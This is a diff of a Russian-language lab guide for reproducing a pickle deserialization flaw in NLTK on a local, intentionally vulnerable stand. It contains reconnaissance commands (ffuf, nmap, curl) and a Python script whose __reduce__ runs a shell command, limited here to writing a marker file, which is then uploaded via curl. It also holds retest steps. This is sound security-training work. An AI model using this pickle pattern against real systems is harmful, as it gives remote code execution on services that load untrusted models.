@@ -23,13 +23,12 @@
 Команды для этого этапа (Kali, только локальный стенд):
 
 ```bash
-export LAB_BASE='http://127.0.0.1:8001'
-curl -sS -i "$LAB_BASE/"
-curl -sS "$LAB_BASE/" | grep -Eo '(href|src|action)="[^"]+"' | sort -u
-curl -sS -i "$LAB_BASE/api/docs/"
-curl -sS -i "$LAB_BASE/api/v1/openapi.json"
+curl -sS -i "http://127.0.0.1:8001/"
+curl -sS "http://127.0.0.1:8001/" | grep -Eo '(href|src|action)="[^"]+"' | sort -u
+curl -sS -i "http://127.0.0.1:8001/api/docs/"
+curl -sS -i "http://127.0.0.1:8001/api/v1/openapi.json"
 test -r /usr/share/seclists/Discovery/Web-Content/common.txt
-ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt -u "$LAB_BASE/FUZZ" -mc all -fc 404 -rate 5 -t 5
+ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt -u "http://127.0.0.1:8001/FUZZ" -mc all -fc 404 -rate 5 -t 5
 ```
 
 ffuf выдаёт только кандидатов. Подтвердите каждый путь curl -i и реальным workflow браузера. Не отправляйте pickle на штатные upload endpoints, пока отдельно не установлено, что endpoint предназначен для NLTK-моделей.
@@ -126,95 +125,50 @@ docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "im
 
 **Приложения:** E-01 upload request/response; E-02 генератор и SHA-256 артефакта; E-03 версия зависимости; E-04 upstream advisory/call chain; E-05 diff и retest. Не публиковать payload, содержащий реальные команды/данные; использовать только безопасный маркер.
 
-## Приложение A. Разбор команд NLTK PoC
+## Приложение A. Полное CLI-воспроизведение без shell-переменных
 
-curl -sS -i показывает HTTP headers/body. Найдите реальную upload-функцию через интерфейс и DevTools Network и зафиксируйте multipart field name. Benign payload генерируется непосредственно в Kali Python heredoc-командой из раздела A.1, поэтому перенос файла с Windows или отдельный checkout на Kali не требуется. В `__reduce__` должен находиться только фиксированный `printf` marker; не добавляйте чтение файлов, секретов, сетевые вызовы или другие команды. В curl -b передаётся тестовая сессия; -F создаёт multipart/form-data; @ указывает локальный файл; filename задаёт имя в multipart; type задаёт заявленный MIME. Успех ограничен маркером и подтверждением TransitionParser.parse. Это не доказывает, что обычная бизнес-логика приложения загружает пользовательские модели, и не разрешает произвольные pickle-файлы.
+### A.1 Разведка загрузочного workflow
 
+```bash
+curl -sS -i http://127.0.0.1:8001/
+curl -sS -i http://127.0.0.1:8001/api/docs/
+curl -sS -i http://127.0.0.1:8001/api/v1/openapi.json
+curl -sS http://127.0.0.1:8001/ | grep -Ein '<form|type=.file|enctype=.multipart/form-data|model|upload'
+```
 
-### A.1 Генерация benign payload в Kali и отправка
+Если пользовательский интерфейс не предоставляет импорт NLTK-модели, зафиксируйте это как ограничение Blackbox. Следующая проверка относится к изолированному upstream fixture endpoint и не доказывает достижимость через обычную бизнес-функцию.
+
+### A.2 Создание benign pickle и отправка
 
 ```bash
 python3 - <<'PY'
 import pickle
 import subprocess
 
-class MarkerPayload:
-    def __reduce__(self):
-        command = "printf NLTK-CVE-78683-OK > /tmp/nltk-cve-78683-lab-proof.txt"
-        return subprocess.check_output, (["/bin/sh", "-c", command],)
-
-with open("lab-model.pkl", "wb") as payload_file:
-    payload_file.write(pickle.dumps(MarkerPayload()))
-print("Created lab-model.pkl")
-PY
-sha256sum lab-model.pkl
-file lab-model.pkl
-curl -sS -i -b reader.cookies -F 'model=@lab-model.pkl;filename=lab-model.pkl;type=application/octet-stream' http://127.0.0.1:8001/_lab/cve/nltk-model/
-```
-
-Python heredoc запускается непосредственно в Kali и создаёт `lab-model.pkl` в текущем каталоге, поэтому отдельный checkout/копирование файла с Windows не требуется. `pickle.dumps` сериализует объект; `__reduce__` задаёт единственное фиксированное действие на целевой стороне — `printf` записывает маркер в `/tmp`, который обработчик читает и удаляет. В curl `-b` передаёт тестовую сессию; `-F` создаёт multipart/form-data; `model=` — точное имя поля обработчика; `@` прикладывает локальный файл; `filename` задаёт имя в multipart; `type` задаёт заявленный MIME. Ожидайте marker и подтверждение `TransitionParser.parse()`. Это доказательство относится к намеренно уязвимому обработчику и не означает, что пользовательские модели загружаются таким образом в обычной бизнес-логике. После теста удалите локальный payload командой `rm -f lab-model.pkl`. Не отправляйте случайный файл и не заменяйте фиксированную команду payload на чтение файлов, секретов или сетевые действия.
-
-### A.2 Negative control, версия зависимости, retest и очистка
-
-Проверьте, что некорректный обычный файл не создаёт marker и отклоняется обработчиком. Затем выполните контрольную загрузку из Kali:
-
-```bash
-printf 'not-a-pickle' > invalid-model.bin
-curl -sS -i -b reader.cookies -F 'model=@invalid-model.bin;filename=invalid-model.bin;type=application/octet-stream' http://127.0.0.1:8001/_lab/cve/nltk-model/
-rm -f invalid-model.bin lab-model.pkl
-```
-
-Ожидается HTTP 400 и JSON с ошибкой типа исключения; отсутствие marker обязательно, но не является самостоятельным доказательством исправления. Удалите локальные файлы только после сохранения их SHA-256 и обезличенных ответов.
-
-Команды ниже выполняются в PowerShell на Windows-хосте:
-
-```powershell
-docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "import nltk; print('NLTK=', nltk.__version__)"
-docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -m pip show nltk
-docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python manage.py test transfer.tests.test_broken_lab.BrokenLabCveTests
-```
-
-Первая команда показывает реально импортируемую версию NLTK; вторая — metadata пакета и место установки; третья запускает regression tests лабораторного vulnerable path. Для исправленного checkout сначала остановите предыдущий Compose project, пересоберите web без cache и поднимите тот же изолированный overlay, чтобы test-only маршрут оставался доступен:
-
-```powershell
-docker compose -f compose.yaml -f compose.vulnerable.yaml down
-docker compose -f compose.yaml -f compose.vulnerable.yaml build --no-cache web
-docker compose -f compose.yaml -f compose.vulnerable.yaml up -d
-docker compose -f compose.yaml -f compose.vulnerable.yaml ps
-docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "import nltk; print('NLTK_VERSION=', nltk.__version__)"
-```
-
-Затем повторите тот же benign payload A.1: исправленная версия должна отклонить pickle до появления marker. Не выполняйте этот retest на broken: ветка сохраняет уязвимый метод для воспроизведения. В отчёте отдельно укажите, что подтверждён upstream sink на isolated endpoint, а не использование NLTK штатным workflow приложения.
-
-
-**Уточнение о regression tests:** BrokenLabCveTests предназначен для воспроизведения уязвимой версии NLTK 3.9.4 и Requests 2.30.0 в ветке broken. Он не является тестом исправления и не должен запускаться как pass-критерий на patched checkout. На исправленном deployment повторите тот же payload A.1, проверьте фактическую версию NLTK и отсутствие marker. Добавьте отдельный patched regression test, который подтверждает безопасный отказ без исполнения pickle gadget; не копируйте vulnerable assertion о появлении marker.
-
-
-## Приложение B. CLI-разведка загрузчика и границы безопасного pickle PoC
-
-```bash
-export LAB_HOST='127.0.0.1'
-export LAB_BASE="http://$LAB_HOST:8001"
-nmap -n -Pn -sT -sV -p 8001 "$LAB_HOST"
-whatweb -a 1 "$LAB_BASE/"
-curl -sS "$LAB_BASE/" -o lab06-index.html
-grep -Ein '<form|type=.file|enctype=.multipart/form-data|model|upload' lab06-index.html
-python3 - <<'PY'
-import pickle, subprocess
 class Marker:
     def __reduce__(self):
-        return subprocess.check_output, (["/bin/sh", "-c", "printf NLTK-CVE-78683-OK > /tmp/nltk-cve-78683-lab-proof.txt"],)
+        return subprocess.check_output, (
+            ["/bin/sh", "-c", "printf NLTK-CVE-78683-OK > /tmp/nltk-cve-78683-lab-proof.txt"],
+        )
+
 with open("lab06-benign-model.pkl", "wb") as stream:
     pickle.dump(Marker(), stream)
 PY
-sha256sum lab06-benign-model.pkl
 file lab06-benign-model.pkl
-curl -sS -i -b reader.cookies \
-  -F 'model=@lab06-benign-model.pkl;filename=lab06-benign-model.pkl;type=application/octet-stream' \
-  "$LAB_BASE/_lab/cve/nltk-model/"
+sha256sum lab06-benign-model.pkl
+curl -sS -i -b reader.cookies -F 'model=@lab06-benign-model.pkl;filename=lab06-benign-model.pkl;type=application/octet-stream' http://127.0.0.1:8001/_lab/cve/nltk-model/
 rm -f lab06-benign-model.pkl
 ```
 
-Nmap/WhatWeb определяют сервис; `grep` ищет публичные upload forms. Если обычный пользовательский workflow не загружает NLTK-модели, зафиксируйте это как ограничение Blackbox: специальный endpoint подтверждает upstream-компонент, а не достижимость через штатную бизнес-функцию. Python создаёт только учебный pickle с фиксированным marker; `sha256sum` фиксирует хэш, `file` определяет формат, `curl -F` отправляет multipart-поле `model`. Успех — ответ с `deserialization_path=TransitionParser.parse` и ожидаемым proof.
+Ожидается JSON с `deserialization_path=TransitionParser.parse` и proof `NLTK-CVE-78683-OK`. Handler удаляет marker в блоке finally. Payload создаёт только один фиксированный временный файл; не используйте чужие pickle, чтение файлов, секретов или сетевые вызовы.
 
-Не используйте чужие pickle, чтение файлов, секретов или сетевые вызовы. Удалите локальный payload после запроса; серверная fixture удаляет marker в блоке очистки. Retest: на исправленной версии NLTK marker не создаётся, небезопасный путь десериализации недостижим; отдельно подтвердите штатную загрузку допустимых данных.
+### A.3 Версия зависимости и retest (PowerShell)
+
+```powershell
+docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "import nltk; print('NLTK:', nltk.__version__)"
+docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python manage.py test transfer.tests.test_broken_lab.BrokenLabCveTests
+curl.exe -sS -i -b reader.cookies -F "model=@lab06-benign-model.pkl;filename=lab06-benign-model.pkl;type=application/octet-stream" http://127.0.0.1:8000/_lab/cve/nltk-model/
+```
+
+Тест на broken проверяет намеренно уязвимый путь. HTTP 404 на защищённом порту подтверждает только изоляцию endpoint; исправление подтверждается обновлением NLTK до поддерживаемой исправленной версии и отдельным regression test, который не допускает небезопасную десериализацию.
+
